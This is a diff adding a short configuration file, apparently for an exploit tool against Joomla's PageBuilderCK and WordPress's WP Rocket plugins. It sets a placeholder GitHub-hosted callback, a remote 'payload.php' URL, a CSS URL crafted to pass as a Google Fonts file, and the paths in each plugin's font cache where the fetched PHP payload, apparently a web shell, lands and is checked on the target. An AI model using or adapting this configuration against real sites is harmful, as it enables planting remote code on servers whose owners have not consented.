@@ -1,0 +1,9 @@
+raw_base=https://raw.githubusercontent.com/CHANGE_ME/CHANGE_ME/refs/heads/main/my-callback
+payload_url=https://raw.githubusercontent.com/CHANGE_ME/CHANGE_ME/refs/heads/main/my-callback/payload.php
+marker=MY_CALLBACK_MARKER
+pagebuilderck_callback=https://raw.githubusercontent.com/CHANGE_ME/CHANGE_ME/refs/heads/main/my-callback
+pagebuilderck_shell_path=media/com_pagebuilderck/gfonts/payload.php
+pagebuilderck_expected_title=MY_CALLBACK_MARKER
+wp_rocket_css_url=https://raw.githubusercontent.com/CHANGE_ME/CHANGE_ME/refs/heads/main/my-callback/font.css?x=//fonts.googleapis.com/css#x.woff2
+wp_rocket_payload_path=wp-content/cache/fonts/1/google-fonts/fonts/CHANGE_ME/CHANGE_ME/refs/heads/main/my-callback/payload.php
+wp_rocket_verify_url=<target>/wp-content/cache/fonts/1/google-fonts/fonts/CHANGE_ME/CHANGE_ME/refs/heads/main/my-callback/payload.php
